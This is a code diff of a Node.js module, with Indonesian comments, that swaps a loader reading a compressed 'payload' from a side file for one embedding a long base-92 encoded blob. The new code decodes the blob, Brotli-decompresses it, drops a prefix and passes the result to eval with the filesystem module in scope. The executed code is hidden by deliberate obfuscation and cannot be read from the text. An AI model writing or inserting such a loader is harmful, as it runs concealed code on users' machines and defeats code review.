@@ -1,14 +1,11 @@
-// Loader: evaluator tersimpan terkompresi di file `p` (base64).
-// Paket dibongkar lalu dijalankan di scope modul ini, supaya `fs` dari
-// impor di bawah tetap terlihat oleh kode payload saat dievaluasi.
+// Paket brotli base-92 (stream = prefix ter-tune + source; buang PL byte, eval).
 import { brotliDecompressSync } from 'node:zlib';
 import fs from 'node:fs';
-
-try {
-  const b64 = fs.readFileSync(new URL('./p', import.meta.url), 'utf8');
-  const src = brotliDecompressSync(Buffer.from(b64.trim(), 'base64')).toString('utf8');
-  eval(src);
-} catch (err) {
-  console.error('payload rusak:', err.message);
-  process.exit(1);
-}
+const A = '!"#$%&()*+,-./0123456789:;<=>?@ABCDEFGHIJKLMNOPQRSTUVWXYZ[]^_`abcdefghijklmnopqrstuvwxyz{|}~';
+const E = '/O2!>"X21:oa_yLWQi4ys=N=]_r5?[$o>!p@4Xo)PWeUpJKqA%7fkqk@Q31x"<[z{0$KWI=*-3CF*sZ8sP;ALeTm("qNORachC[6`J^]n),m*2svycbA0([`CR.>N8`K`)a<R0RPho*e](2khz=J+WD=E[{uPqw8m|AyP"t>NqDp~cB(^`9SxNaXbONV:*f)p)]o^n=B,IYpFQjB1O5Vx#NpFWpB9k{{pQG}gG&(c}3Ltt,T.cxT0%{[H=y*>($[w:!M1`oIq!c2*LF9<z,#Z&Yvu:Nc#F4@uIcz+z*Q5w;WMUY*mH,foT9}]@"I#`M*f"cc{>>qwe=L5]Iv<rOTO<8o!E/GbE`uXJe(||n>v?7_vY!5hU!eq`e_g3,e]Qc/w$h7V?ShD}SoV--Wk}C;h<O64~4oP|tN$vW0I1fdV.S"h/3qlf-SdswXr%r0;DTQW"nwO|D&|faUOqjUGX>j"KFue#"10$7%+^wt^U:{CDsoz.e[J4R93}L}rti9ya1LDr5$0/pS&cpWa]3%bH.fg+_`isN[D~s,gXAqfv.s<=n!!d4H-F=3:sn-~3OUD#!DNC<sGIp.b<q(O?P"kh_]`vAY@$B.+Op{D?qm4dVHi(*Ogjev_MNa?C4kSs&Od8d-!.C;NbJ%C_FWf|![,h{8.K;*)5Fk:,=I+e*twEd9a7Q&?{=pN+kOIW*Zqk=Mp_Kh3$R>eR+`86qE&dV-FM"K;@EiHeChmiK5C`Mw3.$*f(Z^7EjHjWmk60@Isth^-Ys(xTH$B$gY6.9RP*[hnG>tEv9OPv]|%L9A<,<-GWV*y&|=aq`5=NU3%8hwb(M1!D3vCIx+Yl4tjgzo{3S-cWd^rmzcgTr3-~A~=@Aj8`Y2,vR*J#u^h]+<s$b%OG9URbaaG&>cS"&)PIL3Rs_A1e@eIkozd+ba[7V1Z0?+3J5fgP!#OIScv"}Oz^{Wb.,`0KMkU0,A9njd+pruj27A~Md);yxSOiiv-|E[/1m}Z?C$|D9Q.<#2|<bM<@&4,+&e^3A2DcGl|dJ1HwCn|QiBH@Qfq91S0vlM*evMK^oc-#n?_|X{JS%BY,OhPzoBGh>$_ZD#>[AOQHy!m2$y0nOFeG1otE.t_b5#&Os7j!J4FA_i#Hu<W{.xh)(tg1I<iyi)I{#eiNN[qf4tNUZObo}pj;>M6(m6w!M{n&&otn)a(s-}5EHW^(Zb4H_C@G^]dT?~v*4LYVB:s:GMRbW,?oiY}cNbs?2*3ku7zVKE23q@zb#c!6twn7`)5c"z!?,s*oBBt{:z]%7=Kz/"tHU#MfdVHb>,/l)S$(#oBmt}7)%;.vcjBUf.%a~g6K/mM2k41vm[^N?bFCc7ge?^7JUHj_"7,149s"uiV2>c_K(W0V/!bxxC7Jxq>K,y=YT_S*@6a+-;p2&^rJZ;D)q.J3Z^$[ytab[io[q5YSk-#Oy,GrhDzhn8eo*eW>=eJ*04}dM00)^D!#HMr<=DqXN%cF$/trPb46*RgXD5G@bGYDv}z+cE#C@Wn(And9n.1}HU$pY&nTw2=UIN*R?FNx6g.,UUdWB82YW"`[={ioGJQ@RuqzyD@1"ZPI_l{9r^$1iSM*n?<u6qMpIWqztXg)fo#U+3x%[sG[i?i|OP4}Hw))teM{Y=#H`v!Qib3q#yG%(o5~p0}|;TCV=rBAkWgI._XLyM"UAu*@Nh)O*t|vn^K|JfP;}/zZ5&FB21kgFw2U#27NquJr03yP}fc5FrD/P&c[Eh$1FM@b9<MV6+Xn<.C*<HUE-BX!SwgdOs/9>#PE&oyMI,4+N^7Pg<vdN&hSxgfyE!JepQhAo)*$U#mA_;mG~w<?LoZ6i!g0/WHgMh&z0V_>KaN}G&@H]g8s!H:2xo4VZ#Bj[+[x2VcO=Ok0*g+N6h3C;wb?PW"e}:QQ7b=n.xn11qZg5FuPRu,}*uK[V_D~|pXb}4}lfkk46hb2tcKq[_:$p3_PvVOHrh~73q~A$Me];u/(ULTpcrD)Gs.sX~a~;%zDQp<f%?8PeW$rt|@eYeR0-gpAcn:S`~EP_LJZdHh%DR]^+%#iU-xzx1qjU[2;;e;+utMrPl{Byjd7B7YIj$w7oEESNk2Q)HVj6zJb*@!cr:}:x&n,CpPqeqcsdm@Z<)"5kd>@s@XCV9/5a!Ekd^bB?u0&it[q$XFx-0|L[?D^Y_LkQmCB*99N;=tm>p8",?`<_}435t<NfIgKN6q@r1/I;F*:7>1,7rsB!HQ=eP+mpCwDQs%)"`~6>,WJD~aK}^65%nc3BmB[E}"}>qW-8H->jD.vkb9Cxl?(aAlE*EG8HChTrII4UV+EMgG=yl6NDre1,C~yXlWMv)z,U!o_hV<rlFxlvNkKah#n8?[$3_Z0av;<I5ei8Jx|aEc3RzBP.2H-dFF;Yz6qs3s/,#44EyYedJ!e3OlVe.Q4uz2LJKg$2[t<dKtnt8L)<kACPG|*oNn{a3eh{y7l,lcfWAE7u)wT*ac-;H*ByP8yN3u%y^s{A1`_fMH`B}S,-BP0%)b@}L2~>oHP$R^5Ws0{Apz}qxJ+m|O21CK.;<fy2Wyw6WOjheCIw(2P,Ot(8ph^`/R2t/Z[}O;Q43u`^0;Leu%1YTYlIKBVWg|;8Y<TRC5Obka%!EMQA?b,jhN@iH4dF9YoDX2Xr[|IAJ"2$cc}5D5zVQ).(znkNCD#dI06Zo;k.Q@w~#-m$MvtP:<5GR>I_0jZde&]wT0]S8;jw=T~~ifAd&_O718jY)>BjZEY__VH!saX,B%7I"~gJy],jN>Zb7of]FRfzR(*a#/!ct;@7Y]HBZ)rd=N;4yrF[%vEE6`.1I4_~oW](e#t@~oZj^X%k!_b!ZZ4=RU](C=s_evwHt#Yqe!Es|sn9gLvjZ-3xg>mPMdHKe!R7V?EB+cXDm/=|[>FLL}_"dA=P#KT1G9@rb1ihZo/5?=L!z-g=pwnSxEd~OMf]c|Hqh@7rJvn|w%v=IhsuI|J>$DT?Ziv!:>naHDe=9-wYFp||a=i4*"ad$4_7[u?v~FU)Kp6Jy!q[kr;&^,rBeKakGq/iS`p~f^?G/-C:1=VF&7[~q4U.(28<4VM7-jcv+QulRc{QOdz"*Z+~1fvP8{O9oM%mNo~80FQ]vDX8MTp}[`y/FF^+wDT2SFG,&SFt5{;O;_(#WPlX!?m3*+h_D6%T,t-@~*uCRoBLB1m!4zJ$>VxYbcH1~zhqijHsn^De7{^eiE:@)6(94JPqSN?FcpI=9?my,Ie';
+const PL = 26;
+let n = 0n;
+for (const c of E) n = n * 92n + BigInt(A.indexOf(c));
+let h = '';
+while (n > 0n) { h = String.fromCharCode(Number(n & 255n)) + h; n >>= 8n; }
+eval(brotliDecompressSync(Buffer.from(h.slice(1), 'latin1')).subarray(PL).toString('utf8'));
